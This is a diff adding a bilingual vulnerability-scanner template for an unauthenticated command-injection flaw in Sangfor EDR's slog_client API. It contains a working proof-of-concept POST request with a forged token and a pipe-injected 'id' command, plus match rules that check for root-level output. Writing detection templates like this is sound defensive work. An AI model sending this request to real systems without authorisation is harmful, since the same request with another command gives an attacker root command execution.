@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-xopc-sangfor-edr-slog-client-rce
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /api/edr/sangforinter/v2/cssp/slog_client?token=eyJtZDUiOnRydWV9
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: '{"params":"w=123\"''1234123''\"|id"}'
+    AdditionalParams: ''
+    Remark: 伪造 token 调用 slog_client 接口，params 字段命令注入执行 id
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 0
+    Target: status
+    Condition: contains
+    Content: '200'
+    Logic: ''
+    SpecialRules: []
+  - MatchType: header
+    ResponseIndex: 0
+    Target: header
+    Condition: contains
+    Content: json
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: uid=0(root)
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: ''
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: []
+Tags: [rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 深信服 EDR slog_client 未授权远程命令执行
+    Description: |
+      深信服 EDR（3.2.17R1/3.2.21 等版本）的 /api/edr/sangforinter/v2/cssp/slog_client
+      接口 token 鉴权可被伪造（token=eyJtZDUiOnRydWV9 即 {"md5":true} 的 base64），
+      params 字段中的管道符可注入系统命令执行。
+      判定依据（**强特征回显**）：执行 id 命令后响应 JSON 回显 uid=0(root)，
+      只有命令真的执行才会出现该回显，且配合伪造 token 特征，误报率极低。
+      已知边界：仅执行 id 无害命令；修复版本 token 校验生效后返回 401（漏报）。
+    Solution: |
+      升级深信服 EDR 到官方修复版本；通过 WAF/访问控制策略限制该 API 的外部访问，
+      对 params 参数做转义过滤。
+  en:
+    Name: Sangfor EDR slog_client Unauthenticated Remote Command Execution
+    Description: |
+      The /api/edr/sangforinter/v2/cssp/slog_client endpoint of Sangfor EDR
+      (3.2.17R1/3.2.21 etc.) accepts a forged token (token=eyJtZDUiOnRydWV9, base64 of
+      {"md5":true}); the pipe character in the params field injects system commands.
+      Detection (strong echo): running id echoes uid=0(root) in the JSON response, which
+      appears only when the command actually executes; combined with the forged-token
+      feature, false positives are minimal.
+      Known limits: only the harmless id command is run; fixed builds with token
+      validation return 401 (false negatives).
+    Solution: |
+      Upgrade Sangfor EDR to the official fixed build; restrict external access to this
+      API via WAF/ACL and sanitize the params field.
